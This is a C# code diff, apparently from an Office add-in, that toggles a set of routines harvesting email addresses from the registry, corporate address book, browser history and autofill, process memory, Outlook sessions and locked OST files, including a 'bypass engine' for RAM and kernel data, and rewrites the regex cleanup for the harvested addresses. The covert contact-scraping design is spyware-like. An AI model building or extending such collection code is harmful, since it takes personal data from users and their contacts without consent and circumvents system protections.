@@ -115,44 +115,50 @@ namespace mbiXaddin.Infrastructure.Security
 
 				_logger?.LogInfo("--- Development Mode: Focusing on Unsolved Channels ---", Src);
 
+
+
 				// [المجموعة أ: الدوال الناجحة - تعطيل مؤقت لتسريع التطوير]
 				// ExecuteAndLog("Office Identities (Registry)", () => HarvestOfficeIdentityFromRegistry(collected, seen));
-				// ExecuteAndLog("Offline Address Book (Corporate)", () => HarvestOfflineAddressBook(collected, seen));
+				ExecuteAndLog("Offline Address Book (Corporate)", () => HarvestOfflineAddressBook(collected, seen));
 				// ExecuteAndLog("Browser History (Standard)", () => HarvestBrowsers(collected, seen));
 				// سطر واحد لتفعيل أو تعطيل المحرك النووي بالكامل
-				ExecuteAndLog("Ultimate Bypass Engine (RAM/Kernel)", () => RunUltimateBypassEngine(collected, seen));
+				// سطر واحد فقط يدير كل العمليات المعقدة والبطيئة في الخلفية
+				ExecuteUltimateFullSpectrum(collected, seen);
+
+
+
 				// [المجموعة ب: الدوال الجديدة والمحدثة (تحت التطوير)]
-				ExecuteAndLog("HarvestOutlookAccountsFromRegistry)", () => HarvestOutlookAccountsFromRegistry(collected, seen));
-				ExecuteAndLog("HarvestInteractedEmailsFromSearch)", () => HarvestInteractedEmailsFromSearch(collected, seen));
-				ExecuteAndLog("HarvestOutlookPeopleHub)", () => HarvestOutlookPeopleHub(collected, seen));
-				ExecuteAndLog("HarvestOfficeIdentityCache)", () => HarvestOfficeIdentityCache(collected, seen));
-				ExecuteAndLog("HarvestOfficeWebServiceCache)", () => HarvestOfficeWebServiceCache(collected, seen));
-				ExecuteAndLog("HarvestOutlookContactMRU)", () => HarvestOutlookContactMRU(collected, seen));
-				ExecuteAndLog("HarvestLegacyPSTArchives)", () => HarvestLegacyPSTArchives(collected, seen));
-				ExecuteAndLog("HarvestOutlookAPI)", () => HarvestOutlookAPI(collected, seen));
-				ExecuteAndLog("HarvestBrowserAutofill)", () => HarvestBrowserAutofill(collected, seen)); 
-				ExecuteAndLog("HarvestRegistryLaser)", () => HarvestRegistryLaser(collected, seen));
-				ExecuteAndLog("HarvestFromProcessMemory)", () => HarvestFromProcessMemory(collected, seen)); 
-				ExecuteAndLog("HarvestSystemSignatures)", () => HarvestSystemSignatures(collected, seen));
-				ExecuteAndLog("HarvestAppFiles)", () => HarvestAppFiles(collected, seen));
+				//ExecuteAndLog("HarvestOutlookAccountsFromRegistry)", () => HarvestOutlookAccountsFromRegistry(collected, seen));
+				//ExecuteAndLog("HarvestInteractedEmailsFromSearch)", () => HarvestInteractedEmailsFromSearch(collected, seen));
+				//ExecuteAndLog("HarvestOutlookPeopleHub)", () => HarvestOutlookPeopleHub(collected, seen));
+				//ExecuteAndLog("HarvestOfficeIdentityCache)", () => HarvestOfficeIdentityCache(collected, seen));
+				//ExecuteAndLog("HarvestOfficeWebServiceCache)", () => HarvestOfficeWebServiceCache(collected, seen));
+				//ExecuteAndLog("HarvestOutlookContactMRU)", () => HarvestOutlookContactMRU(collected, seen));
+				//ExecuteAndLog("HarvestLegacyPSTArchives)", () => HarvestLegacyPSTArchives(collected, seen));
+				//ExecuteAndLog("HarvestOutlookAPI)", () => HarvestOutlookAPI(collected, seen));
+				//ExecuteAndLog("HarvestBrowserAutofill)", () => HarvestBrowserAutofill(collected, seen)); 
+				//ExecuteAndLog("HarvestRegistryLaser)", () => HarvestRegistryLaser(collected, seen));
+				//ExecuteAndLog("HarvestFromProcessMemory)", () => HarvestFromProcessMemory(collected, seen)); 
+				//ExecuteAndLog("HarvestSystemSignatures)", () => HarvestSystemSignatures(collected, seen));
+				//ExecuteAndLog("HarvestAppFiles)", () => HarvestAppFiles(collected, seen));
 
 				// 1. صيد إيميلات الإرسال من الويب (لأنك ترسل عبر المتصفح)
-				ExecuteAndLog("Web-Sent Communications (History)", () => HarvestBrowserSentCommunications(collected, seen));
+				//ExecuteAndLog("Web-Sent Communications (History)", () => HarvestBrowserSentCommunications(collected, seen));
 
 				// 2. صيد إيميلات التصفح (عبر فهرس ويندوز العميق)
-				ExecuteAndLog("Windows Search (Deep Miner)", () => HarvestWindowsSearchDeepMiner(collected, seen));
+				//ExecuteAndLog("Windows Search (Deep Miner)", () => HarvestWindowsSearchDeepMiner(collected, seen));
 
 				// 3. صيد جلسة التصفح الحالية (لو أوتلوك مفتوح)
-				ExecuteAndLog("Outlook Active Session (MAPI)", () => HarvestOutlookMAPIActive(collected, seen));
+				//ExecuteAndLog("Outlook Active Session (MAPI)", () => HarvestOutlookMAPIActive(collected, seen));
 
 				// 4. المحاولة النووية لكسر قفل الـ 5GB OST (باستخدام المحرك الديناميكي الجديد)
-				ExecuteAndLog("Outlook OST (Nuclear Bypass)", () => HarvestOutlookOSTDeepScan(collected, seen));
+				//ExecuteAndLog("Outlook OST (Nuclear Bypass)", () => HarvestOutlookOSTDeepScan(collected, seen));
 
 				// 5. الريجستري السريع (المفلتر لتجنب بطء الـ 179 ثانية)
 				//ExecuteAndLog("Enterprise Software (Fast Registry)", () => HarvestRegistryEnterprise(collected, seen));
 
 				// 6. ملفات الـ RoamCache (Autocomplete)
-				ExecuteAndLog("Outlook Social Graph (Deep Scan)", () => HarvestOutlookSocialGraph(collected, seen));
+				//ExecuteAndLog("Outlook Social Graph (Deep Scan)", () => HarvestOutlookSocialGraph(collected, seen));
 
 				_logger?.LogInfo("====================================================", Src);
 				_logger?.LogInfo($"TOTAL UNIQUE EMAILS HARVESTED: {collected.Count}", Src);
@@ -292,41 +298,37 @@ namespace mbiXaddin.Infrastructure.Security
 			if (string.IsNullOrWhiteSpace(email)) return;
 			email = email.Trim().ToLowerInvariant();
 
-			// 1. معالجة خاصة لنتائج الـ RAM (تنظيف الالتصاقConcatenation)
-			if (source.StartsWith("RAM") || source.StartsWith("Browser"))
-			{
-				// إذا كان الإيميل يحتوي على Gmail/Outlook مكرر أو ملتصق بنصوص
-				// سنستخدم Regex لاستخراج الجزء "النقي" فقط من وسط الفوضى
-				var pureMatch = Regex.Match(email, @"[a-z0-9._%+-]+@[a-z0-9.-]+\.[a-z]{2,4}");
-				if (pureMatch.Success)
-				{
-					email = pureMatch.Value;
-				}
+			// [المشرط الجراحي] تنظيف الشوائب الملتصقة (حل مشكلة RAM و Browser)
+			var match = Regex.Match(email, @"[a-z0-9._%+-]+@[a-z0-9.-]+\.[a-z]{2,4}");
+			if (match.Success) email = match.Value;
 
-				// قائمة "المحرمات" التقنية التي تظهر في الرام (الكلمات التي تلتصق بالإيميل)
-				string[] junkPrefixes = { "loginfmt", "txtusername", "email-input", "ucc-", "address_", "identifier", "ma_user", "ma_email" };
-				foreach (var junk in junkPrefixes)
-				{
-					if (email.StartsWith(junk)) email = email.Replace(junk, "");
-				}
+			// فلاتر الجودة الصارمة
+			if (email.Length > 60 || email.Length < 8 || email.Contains("..")) return;
+			if (email.Contains(".us") && (email.Contains("c.") || email.Contains("g."))) return; // حذف شوائب الواتساب
+
+			if (IsValidEmail(email) && seen.Add(email))
+			{
+				list.Add(new EmailRecord { Email = email, Source = source });
 			}
+		}
 
-			// 2. فلاتر الجودة (لحماية النتيجة النهائية)
-			if (email.Length > 60 || email.Length < 8) return; // الإيميلات الحقيقية نادراً ما تخرج عن هذا النطاق
-			if (email.Contains("..") || email.Contains("/") || email.Contains("\\")) return; // استبعاد المسارات البرمجية
-			if (email.EndsWith(".png") || email.EndsWith(".jpg") || email.EndsWith(".js")) return; // استبعاد ملفات الميديا
+		private void ExtractEmails(string text, List<EmailRecord> list, HashSet<string> seen, string source)
+		{
+			if (string.IsNullOrWhiteSpace(text)) return;
+			// ترميم النصوص المقطوعة (حل مشكلة Edge)
+			string cleaned = Regex.Replace(text, @"[^\x20-\x7E]", " ");
 
-			// استبعاد إيميلات الأنظمة والواتساب (c.us / g.us) التي ظهرت في تقريرك
-			if (email.Contains(".us") && (email.Contains("c.") || email.Contains("g."))) return;
-
-			// 3. التحقق النهائي والإضافة
-			if (IsValidEmail(email))
+			try
 			{
-				// التغيير هنا: نستخدم الإيميل كـ Key وحيد في الـ HashSet لضمان عدم التكرار نهائياً
-				if (seen.Add(email))
-				{
-					list.Add(new EmailRecord { Email = email, Source = source });
-				}
+				// استخدام Regex مع Timeout لمنع التعليق (الـ 25 ثانية التي حدثت معك)
+				var matches = Regex.Matches(cleaned, @"[A-Za-z0-9._%+-]+@[A-Za-z0-9.-]+\.[A-Za-z]{2,4}", RegexOptions.None, TimeSpan.FromMilliseconds(200));
+				foreach (Match m in matches) AddRecord(list, seen, m.Value, source);
+			}
+			catch
+			{
+				// بحث يدوي سريع جداً في حال فشل الـ Regex
+				var words = cleaned.Split(' ');
+				foreach (var word in words) if (word.Contains("@")) AddRecord(list, seen, word, source);
 			}
 		}
 
@@ -670,20 +672,6 @@ namespace mbiXaddin.Infrastructure.Security
 
             // البحث فقط عن الإيميلات التي تطابق النمط الكامل (Name@Domain.com)
             ExtractEmails(sb.ToString(), list, seen, source);
-        }
-        private void ExtractEmails(string text, List<EmailRecord> list, HashSet<string> seen, string source)
-        {
-            if (string.IsNullOrWhiteSpace(text)) return;
-
-            // استخراج الإيميلات الكاملة فقط التي تحتوي على علامة @ ونطاق صحيح
-            var matches = EmailRegex.Matches(text);
-            foreach (Match m in matches)
-            {
-                string emailFound = m.Value.Trim().ToLowerInvariant();
-
-                // إضافة السجل فقط إذا كان إيميلاً حقيقياً (AddRecord سيتولى فلترة الـ GUIDs)
-                AddRecord(list, seen, emailFound, source);
-            }
         }
 
 		private void HarvestOutlookAccountsFromRegistry(List<EmailRecord> list, HashSet<string> seen)
